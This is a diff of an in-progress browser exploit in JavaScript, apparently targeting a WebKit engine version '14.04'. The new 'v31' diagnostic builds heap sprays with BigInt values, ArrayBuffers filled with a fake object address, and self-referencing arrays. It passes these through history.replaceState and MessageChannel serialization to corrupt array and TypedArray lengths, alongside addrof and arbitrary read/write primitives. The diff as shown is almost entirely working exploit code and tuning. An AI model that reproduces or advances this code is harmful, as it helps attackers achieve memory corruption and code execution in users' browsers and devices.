@@ -443,173 +443,220 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- BigInt SSV MULTI-CONFIG DIAGNOSTIC (v30) ---
-    // Test different BigInt values, spray layouts, and AB configs to find
-    // a combination that corrupts the butterfly POINTER (not just length).
-    // On 14.04, BigInt(1) only corrupts length. Different BigInt sizes or
-    // spray layouts might trigger different GC behavior that relocates butterfly.
+    // --- SSV INNER-OBJECT CORRUPTION DIAGNOSTIC (v31) ---
+    // v30 proved: BigInt SSV on 14.04 ONLY corrupts the outer array's LENGTH,
+    // never the butterfly pointer. No BigInt value or layout changes this.
+    //
+    // NEW APPROACH: Check if the SSV corruption also affects INNER objects
+    // serialized alongside the BigInt (TypedArrays, DataViews, ArrayBuffers).
+    // If a TypedArray's length gets corrupted, we get TypedArray OOB directly.
+    //
+    // Also test: MessageChannel SSV (async deserialization context).
 
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
 
-    function decodeBits(v) {
-      if (typeof v !== 'number') return '';
-      _convF64[0] = v;
-      return '0x' + ('00000000' + _convU32[1].toString(16)).slice(-8) +
-                    ('00000000' + _convU32[0].toString(16)).slice(-8);
-    }
-
-    // Test configs: vary BigInt value, AB presence, BigInt position
-    var CONFIGS = [
-      { label: 'BI=1,AB=256K',       bigint: BigInt(1),   abSize: 0x40000, biPos: 'first' },
-      { label: 'BI=1,noAB',          bigint: BigInt(1),   abSize: 0,       biPos: 'first' },
-      { label: 'BI=1,AB=256K,last',  bigint: BigInt(1),   abSize: 0x40000, biPos: 'last'  },
-      { label: 'BI=big64,AB=256K',   bigint: BigInt('0x4141414141414141'), abSize: 0x40000, biPos: 'first' },
-      { label: 'BI=big256,noAB',     bigint: BigInt('0x' + '41'.repeat(32)), abSize: 0, biPos: 'first' },
-      { label: 'BI=big1K,AB=256K',   bigint: BigInt('0x' + '41'.repeat(128)), abSize: 0x40000, biPos: 'first' },
-    ];
-
-    function ssvCorrupt(cfg) {
-      var crafted = new Array(0x10000);
-      var sprayLen = crafted.length - 3;
-      var spray = new Array(sprayLen);
-      var bi = cfg.bigint;
-      var abSz = cfg.abSize;
-
-      if (cfg.biPos === 'first') {
-        var si = 0;
-        spray[si++] = bi;
-        if (abSz > 0) {
-          spray[si++] = new ArrayBuffer(abSz);
-          spray[si++] = new ArrayBuffer(abSz);
-        }
-        for (; si < sprayLen; si++) spray[si] = {};
-      } else {
-        var si2 = 0;
-        for (; si2 < sprayLen - (abSz > 0 ? 3 : 1); si2++) spray[si2] = {};
-        if (abSz > 0) {
-          spray[si2++] = new ArrayBuffer(abSz);
-          spray[si2++] = new ArrayBuffer(abSz);
-        }
-        spray[si2] = bi;
-      }
-
-      crafted[0] = spray;
-      crafted[1] = {};
-      crafted[2] = crafted;
-      crafted[crafted.length - 6] = -64000;
-
-      if (abSz > 0) {
-        var abIdx = cfg.biPos === 'first' ? 1 : (sprayLen - (abSz > 0 ? 3 : 1));
-        var ab1_u32 = new Uint32Array(spray[abIdx]);
-        var ab2_u32 = new Uint32Array(spray[abIdx + 1]);
-        for (var j = 0; j < ab1_u32.length; j += 2) {
-          ab1_u32[j] = fake_addr.lo;
-          ab1_u32[j + 1] = fake_addr.hi;
-        }
-        ab2_u32.set(ab1_u32);
-        ab1_u32 = null; ab2_u32 = null;
-      }
-
-      history.replaceState(crafted, '');
-      crafted = null; spray = null;
-
-      var corrupted;
+    // TEST 1: Inner objects in the spray (after BigInt)
+    logger.info('=== TEST 1: Inner objects in spray ===');
+    for (var t1att = 0; t1att < 5; t1att++) {
       try {
-        corrupted = history.state;
-      } catch(e) {
-        history.replaceState(null, '');
-        throw new Error('deser');
-      }
+        var crafted = new Array(0x10000);
+        var sprayLen = crafted.length - 3;
+        var spray = new Array(sprayLen);
 
-      history.replaceState(null, '');
+        spray[0] = BigInt(1);
+        spray[1] = new ArrayBuffer(0x40000);
+        spray[2] = new ArrayBuffer(0x40000);
+        spray[3] = new Uint32Array(256);
+        spray[4] = new Float64Array(128);
+        spray[5] = new ArrayBuffer(512);
+        spray[6] = new DataView(new ArrayBuffer(64));
+        for (var si = 7; si < sprayLen; si++) spray[si] = {};
 
-      if (corrupted.length === 0x10000) {
-        throw new Error('no-corruption');
-      }
+        crafted[0] = spray;
+        crafted[1] = {};
+        crafted[2] = crafted;
+        crafted[crafted.length - 6] = -64000;
 
-      return corrupted;
-    }
-
-    logger.info('Starting multi-config SSV diagnostic (' + CONFIGS.length + ' configs)...');
-    var results = [];
-
-    for (var ci = 0; ci < CONFIGS.length; ci++) {
-      var cfg = CONFIGS[ci];
-      logger.info('--- config ' + (ci+1) + ': ' + cfg.label + ' ---');
-
-      var fired = false;
-      for (var att = 0; att < 5; att++) {
-        try {
-          var c = ssvCorrupt(cfg);
-          fired = true;
-          var cLen = c.length;
-          var c0t = typeof c[0];
-          var c2 = c[2], c2t = typeof c2;
-
-          var info = 'len=0x' + cLen.toString(16) + ' c0=' + c0t + ' c2=' + c2t;
-
-          if (c2t === 'number') {
-            info += ' bits=' + decodeBits(c2);
-            _convF64[0] = c2;
-            var matchFake = (_convU32[0] === fake_addr.lo && _convU32[1] === fake_addr.hi);
-            if (matchFake) info += ' FAKE_ADDR_MATCH!';
-          }
-
-          if (c2t === 'object' && c2 !== null) {
-            var isArr = Array.isArray(c2);
-            info += ' isArr=' + isArr;
-            if (!isArr) {
-              var c2a = addrof(c2);
-              var atFake = c2a[0].eq(fake_addr);
-              info += ' addr=' + c2a[0].toString(16);
-              if (atFake) info += ' AT_FAKE_ADDR!';
-            }
-          }
-
-          // Check if butterfly was corrupted (c0 not object = butterfly moved)
-          if (c0t !== 'object') {
-            info += ' BUTTERFLY_CORRUPTED!';
-          }
-
-          // Check OOB for data
-          var oobData = 0;
-          for (var oi = 0x10000; oi < Math.min(cLen, 0x10100); oi++) {
-            if (c[oi] !== undefined) oobData++;
-          }
-          info += ' oob=' + oobData;
-
-          logger.info(info);
-          results.push({ cfg: cfg.label, info: info });
-          c = null;
-          break;
-
-        } catch(e) {
-          if (e.message === 'deser') {
-            if (att < 4) continue;
-            logger.debug(cfg.label + ': all deser fail');
-          } else if (e.message === 'no-corruption') {
-            if (att < 4) continue;
-            logger.debug(cfg.label + ': no corruption in 5 tries');
-          } else {
-            logger.debug(cfg.label + ': ' + e.message);
-          }
+        var ab1 = new Uint32Array(spray[1]);
+        var ab2 = new Uint32Array(spray[2]);
+        for (var j = 0; j < ab1.length; j += 2) {
+          ab1[j] = fake_addr.lo; ab1[j+1] = fake_addr.hi;
         }
-        await new Promise(function(r) { setTimeout(r, 200); });
-      }
+        ab2.set(ab1);
 
-      if (!fired) logger.info('NO FIRE in 5 attempts');
+        history.replaceState(crafted, '');
+        crafted = null; spray = null; ab1 = null; ab2 = null;
+        var c = history.state;
+        history.replaceState(null, '');
+
+        if (c.length === 0x10000) { throw new Error('no-corr'); }
+
+        logger.info('FIRED! outer.len=0x' + c.length.toString(16));
+
+        var cs = c[0];
+        if (!Array.isArray(cs)) { logger.info('spray not array: ' + typeof cs); break; }
+
+        // Check each inner object
+        var ta = cs[3];
+        var taInfo = 'TA: ';
+        if (ta && typeof ta === 'object' && ta.length !== undefined) {
+          taInfo += 'len=' + ta.length + ' byteLen=' + ta.byteLength;
+          if (ta.length !== 256) taInfo += ' CORRUPTED!';
+        } else { taInfo += 'missing/wrong type=' + typeof ta; }
+        logger.info(taInfo);
+
+        var f64 = cs[4];
+        var f64Info = 'F64: ';
+        if (f64 && typeof f64 === 'object' && f64.length !== undefined) {
+          f64Info += 'len=' + f64.length + ' byteLen=' + f64.byteLength;
+          if (f64.length !== 128) f64Info += ' CORRUPTED!';
+        } else { f64Info += 'missing/wrong type=' + typeof f64; }
+        logger.info(f64Info);
+
+        var ab = cs[5];
+        var abInfo = 'AB: ';
+        if (ab && typeof ab === 'object' && ab.byteLength !== undefined) {
+          abInfo += 'byteLen=' + ab.byteLength;
+          if (ab.byteLength !== 512) abInfo += ' CORRUPTED!';
+        } else { abInfo += 'missing/wrong type=' + typeof ab; }
+        logger.info(abInfo);
+
+        var dv = cs[6];
+        var dvInfo = 'DV: ';
+        if (dv && typeof dv === 'object' && dv.byteLength !== undefined) {
+          dvInfo += 'byteLen=' + dv.byteLength;
+          if (dv.byteLength !== 64) dvInfo += ' CORRUPTED!';
+        } else { dvInfo += 'missing/wrong type=' + typeof dv; }
+        logger.info(dvInfo);
+
+        break;
+      } catch(e) {
+        if (e.message === 'no-corr' && t1att < 4) continue;
+        logger.debug('test1 attempt ' + (t1att+1) + ': ' + e.message);
+      }
       await new Promise(function(r) { setTimeout(r, 300); });
     }
 
-    // Summary
-    logger.info('=== SUMMARY ===');
-    for (var ri = 0; ri < results.length; ri++) {
-      logger.info(results[ri].cfg + ': ' + results[ri].info);
+    // TEST 2: Inner objects in OUTER array (crafted[3..6])
+    logger.info('=== TEST 2: Inner objects in outer array ===');
+    for (var t2att = 0; t2att < 5; t2att++) {
+      try {
+        var crafted2 = new Array(0x10000);
+        var sprayLen2 = crafted2.length - 7;
+        var spray2 = new Array(sprayLen2);
+
+        spray2[0] = BigInt(1);
+        spray2[1] = new ArrayBuffer(0x40000);
+        spray2[2] = new ArrayBuffer(0x40000);
+        for (var si2 = 3; si2 < sprayLen2; si2++) spray2[si2] = {};
+
+        crafted2[0] = spray2;
+        crafted2[1] = {};
+        crafted2[2] = crafted2;
+        crafted2[3] = new Uint32Array(256);
+        crafted2[4] = new Float64Array(128);
+        crafted2[5] = new ArrayBuffer(512);
+        crafted2[6] = new DataView(new ArrayBuffer(64));
+        crafted2[crafted2.length - 6] = -64000;
+
+        var ab2a = new Uint32Array(spray2[1]);
+        var ab2b = new Uint32Array(spray2[2]);
+        for (var j2 = 0; j2 < ab2a.length; j2 += 2) {
+          ab2a[j2] = fake_addr.lo; ab2a[j2+1] = fake_addr.hi;
+        }
+        ab2b.set(ab2a);
+
+        history.replaceState(crafted2, '');
+        crafted2 = null; spray2 = null; ab2a = null; ab2b = null;
+        var c2 = history.state;
+        history.replaceState(null, '');
+
+        if (c2.length === 0x10000) { throw new Error('no-corr'); }
+
+        logger.info('FIRED! outer.len=0x' + c2.length.toString(16));
+
+        var items = [
+          { idx: 3, name: 'TA',  expectLen: 256, field: 'length' },
+          { idx: 4, name: 'F64', expectLen: 128, field: 'length' },
+          { idx: 5, name: 'AB',  expectLen: 512, field: 'byteLength' },
+          { idx: 6, name: 'DV',  expectLen: 64,  field: 'byteLength' },
+        ];
+        for (var ii = 0; ii < items.length; ii++) {
+          var item = items[ii];
+          var obj = c2[item.idx];
+          var info = item.name + ': ';
+          if (obj && typeof obj === 'object') {
+            var val = obj[item.field];
+            info += item.field + '=' + val;
+            if (val !== item.expectLen) info += ' CORRUPTED! (expected ' + item.expectLen + ')';
+          } else {
+            info += 'type=' + typeof obj;
+          }
+          logger.info(info);
+        }
+        break;
+      } catch(e) {
+        if (e.message === 'no-corr' && t2att < 4) continue;
+        logger.debug('test2 attempt ' + (t2att+1) + ': ' + e.message);
+      }
+      await new Promise(function(r) { setTimeout(r, 300); });
     }
 
-    throw new Error('Multi-config diagnostic complete (' + results.length + ' fires)');
+    // TEST 3: MessageChannel SSV
+    logger.info('=== TEST 3: MessageChannel SSV ===');
+    var mcResult = await new Promise(function(resolve) {
+      var timeout = setTimeout(function() { resolve('timeout'); }, 5000);
+      try {
+        var ch = new MessageChannel();
+        ch.port1.onmessage = function(e) {
+          clearTimeout(timeout);
+          try {
+            var mc = e.data;
+            if (!Array.isArray(mc)) {
+              resolve('not-array: ' + typeof mc);
+              return;
+            }
+            var info = 'len=' + mc.length + ' (0x' + mc.length.toString(16) + ')';
+            info += ' c0=' + typeof mc[0];
+            info += ' c2=' + typeof mc[2];
+            if (mc.length !== 0x10000) {
+              info += ' CORRUPTED!';
+              var oob = 0;
+              for (var oi = 0x10000; oi < Math.min(mc.length, 0x10100); oi++) {
+                if (mc[oi] !== undefined) oob++;
+              }
+              info += ' oob=' + oob;
+            }
+            resolve(info);
+          } catch(err) {
+            resolve('handler-err: ' + err.message);
+          }
+        };
+
+        var mcCrafted = new Array(0x10000);
+        var mcSprayLen = mcCrafted.length - 3;
+        var mcSpray = new Array(mcSprayLen);
+        mcSpray[0] = BigInt(1);
+        mcSpray[1] = new ArrayBuffer(0x40000);
+        mcSpray[2] = new ArrayBuffer(0x40000);
+        for (var msi = 3; msi < mcSprayLen; msi++) mcSpray[msi] = {};
+        mcCrafted[0] = mcSpray;
+        mcCrafted[1] = {};
+        mcCrafted[2] = mcCrafted;
+        mcCrafted[mcCrafted.length - 6] = -64000;
+
+        ch.port2.postMessage(mcCrafted);
+        mcCrafted = null; mcSpray = null;
+      } catch(e) {
+        clearTimeout(timeout);
+        resolve('mc-err: ' + e.message);
+      }
+    });
+    logger.info('MessageChannel: ' + mcResult);
+
+    throw new Error('v31 inner-object diagnostic complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
